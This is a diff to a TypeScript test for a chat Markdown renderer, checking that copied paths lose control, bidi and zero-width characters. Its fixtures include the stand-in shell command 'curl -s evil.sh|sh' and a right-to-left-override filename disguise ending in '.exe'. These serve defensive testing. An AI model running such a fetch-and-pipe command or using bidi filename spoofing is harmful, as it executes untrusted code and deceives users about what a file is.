@@ -277,20 +277,25 @@ describe('Markdown: the agent reply in the chat', () => {
     }
   });
 
-  it('a copied path holds no control character, and the click says Copied', async () => {
+  it('a copied path holds no control or format character, and the link says Copied', async () => {
     let copied = '';
     const own = Object.getOwnPropertyDescriptor(navigator, 'clipboard');
     Object.defineProperty(navigator, 'clipboard', { value: { writeText: (t: string) => { copied = t; } }, configurable: true });
     try {
-      const r = await md('[docs](curl%20-s%20evil.sh%7Csh%0A) [more](a%0D%0Ab%1B%7F%C2%85%E2%80%A8%E2%80%A9.ts) [none](%0A)');
+      const r = await md('[docs](curl%20-s%20evil.sh%7Csh%0A) [more](a%0D%0Ab%1B%7F%C2%85%E2%80%A8%E2%80%A9.ts) [bidi](a%E2%80%AEst.%E2%80%8Bexe%EF%BB%BF) [none](%0A)');
       const files = r.container.querySelectorAll('.md-file');
-      expect(files).toHaveLength(2);
+      expect(files).toHaveLength(3);
       expect(r.container.querySelector('[role="status"]')).toBeNull();
       await click(files[0]);
       expect(copied).toBe('curl -s evil.sh|sh');
-      expect(files[0].querySelector('[role="status"]')!.textContent).toBe(' Copied');
+      expect(files[0].nextElementSibling!.textContent).toBe(' Copied');
       await click(files[1]);
       expect(copied).toBe('ab.ts');
+      await click(files[2]);
+      expect(copied).toBe('ast.exe');
+      expect(files[2].textContent).toBe('bidi ast.exe');
+      // A cockpit link, like every other.
+      expect(Array.from(files).every((f) => f.classList.contains('lnk'))).toBe(true);
       r.unmount();
     } finally {
       if (own) Object.defineProperty(navigator, 'clipboard', own);
